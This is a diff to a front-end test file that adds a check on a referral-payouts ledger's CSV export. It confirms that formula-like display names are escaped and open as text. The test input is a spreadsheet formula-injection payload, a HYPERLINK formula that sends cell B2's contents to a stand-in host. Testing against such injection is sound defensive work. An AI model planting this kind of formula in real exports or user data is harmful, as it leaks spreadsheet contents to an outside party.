@@ -29,6 +29,12 @@ vi.mock("@/lib/api/adminModulesApi", () => api);
 vi.mock("react-hot-toast", () => ({
   default: { error: vi.fn(), success: vi.fn() },
 }));
+// The real CSV builder runs; only the browser download is captured.
+const csvDownload = vi.hoisted(() => ({ downloadCsv: vi.fn() }));
+vi.mock("@/lib/csvExport", async (importOriginal) => ({
+  ...(await importOriginal<typeof import("@/lib/csvExport")>()),
+  downloadCsv: csvDownload.downloadCsv,
+}));
 
 import ReferralPayoutsLedger from "./ReferralPayoutsLedger";
 
@@ -240,5 +246,34 @@ describe("ReferralPayoutsLedger receipt", () => {
     await waitFor(() => {
       expect(api.getReferralReceipt).toHaveBeenCalledWith("u1");
     });
+  });
+});
+
+describe("ReferralPayoutsLedger CSV export", () => {
+  it("given a display name a spreadsheet would run as a formula > then the export keeps the columns and opens it as text", async () => {
+    setViewport(1280);
+    const row = {
+      ...ROW,
+      inviterName: '=HYPERLINK("https://x.test/?"&B2,"open")',
+      friendName: "Lee, Ann",
+    };
+    api.getReferralPayouts.mockResolvedValue(page([row]));
+    renderLedger();
+    await screen.findByText("Lee, Ann");
+
+    await userEvent.click(screen.getByRole("button", { name: "Export CSV" }));
+
+    await waitFor(() => {
+      expect(csvDownload.downloadCsv).toHaveBeenCalledTimes(1);
+    });
+    const [filename, csv] = csvDownload.downloadCsv.mock.calls[0] as [
+      string,
+      string,
+    ];
+    expect(filename).toBe("referral-payouts.csv");
+    expect(csv.split("\r\n")).toEqual([
+      "paid_at,inviter,inviter_id,friend,friend_id,conversion_id,bonus_THB",
+      '2026-09-09T00:00:00.000Z,"\'=HYPERLINK(""https://x.test/?""&B2,""open"")",u3,"Lee, Ann",u1,4419023,32',
+    ]);
   });
 });
